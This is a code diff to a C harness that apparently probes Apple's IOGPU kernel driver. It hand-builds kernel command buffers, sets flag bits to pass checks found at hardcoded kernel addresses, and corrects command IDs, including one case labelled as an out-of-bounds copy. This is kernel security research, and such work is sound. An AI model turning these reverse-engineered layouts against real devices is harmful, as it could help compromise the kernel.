@@ -1927,8 +1927,10 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
                                         if (ci == 17 || ci == 23 || ci == 24 || ci == 25) {
                                             // 0xfffffff0083b0948 enforces (cmdData[0x240] ^ cmdData[0x7b8]) & 1 == 0
+                                            // 0xfffffff0083b08cc -> parsed[0x1b9] from cmdData[0x888] (& 1), required by 0xfffffff008343048 (else st=0xc)
                                             cmdData[0x240] |= 0x01U;
                                             cmdData[0x7b8] |= 0x01U;
+                                            cmdData[0x888] |= 0x01U;
                                         }
                                         if (ci == 24) {
                                             uint32_t *c1Counts = (uint32_t *)(cmdData + 0xc8 + 0x34);
@@ -1961,6 +1963,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
                                         cmdData[0x240] |= 0x01U;
                                         cmdData[0x7b8] |= 0x01U;
+                                        cmdData[0x888] |= 0x01U;
                                     }
                                     uint8_t *innerDesc = cmdData + 0x9a8U;
                                     uint32_t innerType = 1U;
@@ -1978,6 +1981,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(innerData + 0x818, dims, sizeof(dims));
                                         innerData[0x240] |= 0x01U;
                                         innerData[0x7b8] |= 0x01U;
+                                        innerData[0x888] |= 0x01U;
                                     }
                                 }
                                 kEnd = totalBytes;
@@ -2036,10 +2040,10 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                         // 4) IOGPUCommandQueue::processKernelCommand (cmd_id = 2..18) surface matrix
                         if (subHitSz > 0) {
                             const char *kcNames[13] = {
-                                "kc_sleep2", "kc_sig3", "kc_wait4", "kc_prot8",
-                                "kc_purge9", "kc_rg15", "kc_task18", "kc_upd16_surf",
+                                "kc_sleep2", "kc_sig3", "kc_wait4", "kc_purge8",
+                                "kc_prot9", "kc_rg15", "kc_task14", "kc_upd16_surf",
                                 "kc_upd16_anon", "kc_cpy17_s2s", "kc_cpy17_s2a",
-                                "kc_upd16_pmwait14", "kc_cpy17_oob"
+                                "kc_upd16_pmwait18", "kc_cpy17_oob"
                             };
                             uint8_t *cqKcIn = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
                             for (int ki = 0; ki < 13; ki++) {
@@ -2082,14 +2086,16 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     memcpy(base + 8, &pt, 4); memcpy(base + 0x10, &val, 8);
                                     kcEnd = sz;
                                 } else if (ki == 3) {
-                                    uint32_t id = 8U, sz = 0x10U;
-                                    uint64_t opts = 0ULL;
-                                    memcpy(base + 0, &id, 4); memcpy(base + 4, &sz, 4); memcpy(base + 8, &opts, 8);
-                                    kcEnd = sz;
-                                } else if (ki == 4) {
-                                    uint32_t id = 9U, sz = 0x10U, cnt = 1U, r0 = resId3 ? resId3 : resId;
+                                    // cmd_id=8: kIOGPUKernelCommandPurgeResources (+8=count, +0xc=resId[])
+                                    uint32_t id = 8U, sz = 0x10U, cnt = 1U, r0 = resId3 ? resId3 : resId;
                                     memcpy(base + 0, &id, 4); memcpy(base + 4, &sz, 4);
                                     memcpy(base + 8, &cnt, 4); memcpy(base + 12, &r0, 4);
+                                    kcEnd = sz;
+                                } else if (ki == 4) {
+                                    // cmd_id=9: kIOGPUKernelCommandSetProtectionOptions (+8=opts < 0x10)
+                                    uint32_t id = 9U, sz = 0x10U;
+                                    uint64_t opts = 0ULL;
+                                    memcpy(base + 0, &id, 4); memcpy(base + 4, &sz, 4); memcpy(base + 8, &opts, 8);
                                     kcEnd = sz;
                                 } else if (ki == 5) {
                                     uint32_t id = 15U, sz = 0xacU, cnt = 1U, r0 = resId;
@@ -2097,21 +2103,23 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     memcpy(base + 8, &cnt, 4); memcpy(base + 12, &r0, 4);
                                     kcEnd = sz;
                                 } else if (ki == 6) {
-                                    uint32_t id = 18U, sz = 0x10U, cnt = 1U, pid32 = (uint32_t)getpid();
+                                    // cmd_id=14: kIOGPUKernelCommandResponsibleTaskIDs (+8=count, +0xc=pid32[])
+                                    uint32_t id = 14U, sz = 0x10U, cnt = 1U, pid32 = (uint32_t)getpid();
                                     memcpy(base + 0, &id, 4); memcpy(base + 4, &sz, 4);
                                     memcpy(base + 8, &cnt, 4); memcpy(base + 12, &pid32, 4);
                                     kcEnd = sz;
                                 } else if (ki == 7 || ki == 8) {
+                                    // cmd_id=16: kIOGPUKernelCommandUpdateMappings (+8=dstResID, +0x10=count, +0x14=entries[])
                                     uint32_t id = 16U, sz = 0x24U;
                                     uint32_t dst = (ki == 7) ? resId : (resId3 ? resId3 : resId);
-                                    uint32_t src = (ki == 7) ? (resId2 ? resId2 : resId) : resId;
                                     uint32_t cnt = 1U;
                                     uint32_t e[4] = { 1U, 0U, 1U, 0U };
                                     memcpy(base + 0, &id, 4); memcpy(base + 4, &sz, 4);
-                                    memcpy(base + 8, &src, 4); memcpy(base + 12, &dst, 4);
+                                    memcpy(base + 8, &dst, 4);
                                     memcpy(base + 16, &cnt, 4); memcpy(base + 20, e, sizeof(e));
                                     kcEnd = sz;
                                 } else if (ki == 9 || ki == 10 || ki == 12) {
+                                    // cmd_id=17: kIOGPUKernelCommandCopyMappings (+8=srcResID, +0xc=dstResID, +0x10=count, +0x14=entries[])
                                     uint32_t id = 17U, sz = 0x24U;
                                     uint32_t src = resId;
                                     uint32_t dst = (ki == 9) ? (resId2 ? resId2 : resId) : (resId3 ? resId3 : resId);
@@ -2122,25 +2130,26 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                     memcpy(base + 16, &cnt, 4); memcpy(base + 20, e, sizeof(e));
                                     kcEnd = sz;
                                 } else {
-                                    // Chain cmd_id=16 (UpdateMappings) + cmd_id=14 (PostMappingWaitEvent) in one submit
+                                    // Chain cmd_id=16 (UpdateMappings) + cmd_id=18 (PostMappingWaitEvent) in one submit
                                     uint32_t id1 = 16U, sz1 = 0x24U;
-                                    uint32_t src = resId, dst = resId2 ? resId2 : (resId3 ? resId3 : resId), cnt = 1U;
+                                    uint32_t dst = resId2 ? resId2 : (resId3 ? resId3 : resId), cnt = 1U;
                                     uint32_t e[4] = { 1U, 0U, 1U, 0U };
                                     memcpy(base + 0, &id1, 4); memcpy(base + 4, &sz1, 4);
-                                    memcpy(base + 8, &src, 4); memcpy(base + 12, &dst, 4);
+                                    memcpy(base + 8, &dst, 4);
                                     memcpy(base + 16, &cnt, 4); memcpy(base + 20, e, sizeof(e));
-                                    uint32_t id2 = 14U, sz2 = 0x18U, pt = evPort36;
+                                    uint32_t id2 = 18U, sz2 = 0x18U, pt = evPort36;
                                     uint64_t val = 11ULL;
                                     memcpy(base + sz1 + 0, &id2, 4); memcpy(base + sz1 + 4, &sz2, 4);
                                     memcpy(base + sz1 + 8, &pt, 4); memcpy(base + sz1 + 16, &val, 8);
                                     kcEnd = sz1 + sz2;
                                 }
+                                // 0xfffffff009d68bec: seg[3] = 0xC0000001 (bit31=end, bit30|1=kernelCmdPairs), seg[2]=pairCount, seg[4..5]=[start,end]
                                 kSeg[0] = 1;
-                                kSeg[2] = 1;
-                                kSeg[6] = 0;
-                                kSeg[7] = kcEnd;
-                                kSeg[8] = 0;
-                                kSeg[11] = 0;
+                                kSeg[1] = 0;
+                                kSeg[2] = 1U;
+                                kSeg[3] = 0xC0000001U;
+                                kSeg[4] = 0U;
+                                kSeg[5] = kcEnd;
                                 memcpy(cbIn + 16, &kcEnd, 4);
                                 uint64_t sc25k[4] = { (uint64_t)qIdKc, 0, 1, (uint64_t)subHitSz };
                                 uint32_t oc25k = 1;
